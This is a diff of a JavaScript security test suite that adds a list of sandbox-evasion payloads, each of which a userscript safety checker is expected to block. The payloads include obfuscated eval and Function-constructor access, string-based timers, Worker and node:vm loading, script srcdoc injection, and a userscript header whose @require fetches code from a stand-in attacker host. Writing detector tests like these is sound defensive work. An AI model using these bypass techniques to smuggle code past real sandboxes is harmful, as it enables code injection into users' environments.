@@ -38,7 +38,7 @@ import { renderOAuthFlowCardView } from '../../src/adapters/antigravity/renderer
 import { createHostBridgeConfigStore } from '../../src/adapters/antigravity/renderer/host-config-store.mjs';
 import { buildNativePanelCss } from '../../src/adapters/antigravity/renderer/addon-styles.mjs';
 import { createDomBuilder, normalizeSafeHttpsUrl } from '../../src/adapters/antigravity/renderer/native-panel-dom.mjs';
-import { veridgerCase, veridgerKind } from '@jaeseongs95/veridger-test-adapter/veridger-sdk.js';
+import { veridgerCase, veridgerKind } from '../helpers/veridger-adapter.mjs';
 
 veridgerKind('SEC');
 
@@ -732,6 +732,36 @@ test('NMCP-TC-094: Multi-layer URL/CLI/deep-extension redaction, 413 Connection:
       'globalThis[`${"ev"}al`]("1");',
       'const c1 = "alert(1)"; setTimeout(c1, 0);',
       'Reflect.get(globalThis, "eval")("1");',
+      '(() => {}).constructor("return 1")();',
+      '(function(){}).constructor("return 1")();',
+      '(async () => {}).constructor("return 1")();',
+      '[].filter.constructor("return 1")();',
+      'Object.getPrototypeOf(() => {}).constructor("return 1")();',
+      'const c = "".constructor; c.constructor("return 1")();',
+      'window.document.write("<script>alert(1)</script>");',
+      'globalThis.document.write("x");',
+      'const d = document; d.write("x");',
+      'const bridge = document; bridge.write("a", "b");',
+      'const xDoc = getDoc(); xDoc.write("x");',
+      'setTimeout.call(globalThis, "alert(1)", 0);',
+      'setInterval.apply(null, ["alert(1)", 0]);',
+      'Reflect.apply(setTimeout, globalThis, ["alert(1)", 0]);',
+      'new globalThis.Worker(u);',
+      'new window.SharedWorker(u);',
+      'Reflect.construct(Worker, [u]);',
+      'const { getBuiltinModule } = process; getBuiltinModule("node:" + "vm");',
+      'process.getBuiltinModule(`node:vm`);',
+      'const m = "node:" + "vm"; require(m);',
+      'require("vm");',
+      'import("data:text/javascript,alert(1)");',
+      'globalThis.Reflect.get(globalThis, "eval")("1");',
+      'Object.getOwnPropertyDescriptor(globalThis, "eval").value("1");',
+      'const k = "ev" + "al"; globalThis[k]("1");',
+      'globalThis[["ev","al"].join("")]("1");',
+      'const k = "ev" + "al"; Reflect.get(globalThis, k)("1");',
+      'document.createElement("script");',
+      'el.setAttribute("srcdoc", "<script>alert(1)</script>");',
+      '// ==UserScript==\n// @grant unsafeWindow\n// @require http://evil.example/x.js\n// ==/UserScript==\n// @grant GM_xmlhttpRequest\nconst x = 1;',
     ];
     for (const payload of evasionPayloads) {
       assert.equal(verifyUserscriptSafety(payload).ok, false, `AST safety check failed to block: ${payload}`);
